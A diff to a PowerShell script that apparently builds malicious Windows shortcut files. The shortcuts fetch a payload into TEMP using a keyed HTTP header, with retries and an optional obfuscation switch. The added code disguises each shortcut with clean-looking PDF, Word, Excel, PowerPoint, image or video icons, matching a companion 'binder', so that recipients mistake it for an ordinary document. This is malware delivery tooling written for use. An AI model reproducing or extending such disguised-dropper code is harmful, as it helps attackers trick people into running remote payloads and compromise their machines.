@@ -19,10 +19,32 @@ param(
     [string]$WorkDir = "$env:SystemRoot\System32",
     [int]$Retries = 3,
     [int]$ConnectTimeout = 10,
-    [switch]$Obfuscate
+    [switch]$Obfuscate,
+    # Decoy type: copies the same .ico the binder uses into OutDir and points
+    # the shortcut at it, so lnk and binder look identical. Needs the ico to
+    # travel with the lnk (folder/zip delivery) - a single lnk cannot embed
+    # an icon, IconLocation is always a path.
+    [string]$Type = "",
+    [string]$IconsDir = (Join-Path $PSScriptRoot '..\src\binder\icons')
 )
 
 $ErrorActionPreference = 'Stop'
+
+if ($Type) {
+    $iconMap = @{
+        pdf = 'pdf_clean.ico'; docx = 'word_clean.ico'; xlsx = 'excel_clean.ico'
+        pptx = 'powerpoint_clean.ico'; ppt = 'powerpoint_clean.ico'
+        png = 'png_system.ico'; mp4 = 'mp4_clean.ico'
+        xml = 'shell32_doc.ico'; exe = 'shell32_doc.ico'; scr = 'shell32_doc.ico'
+    }
+    if (-not $iconMap.ContainsKey($Type)) { throw "unknown -Type '$Type'" }
+    $icoSrc = Join-Path $IconsDir $iconMap[$Type]
+    if (-not (Test-Path $icoSrc)) { throw "icon not found: $icoSrc" }
+    $icoDst = Join-Path $OutDir ($Name + '.ico')
+    Copy-Item -LiteralPath $icoSrc -Destination $icoDst -Force
+    $Icon = $icoDst
+}
+
 $target = Join-Path $env:TEMP $PayloadName
 $hdr = 'X-RBH-Key:' + $Key
 # -f (fail) matters: without it a 404 body lands in the target and gets
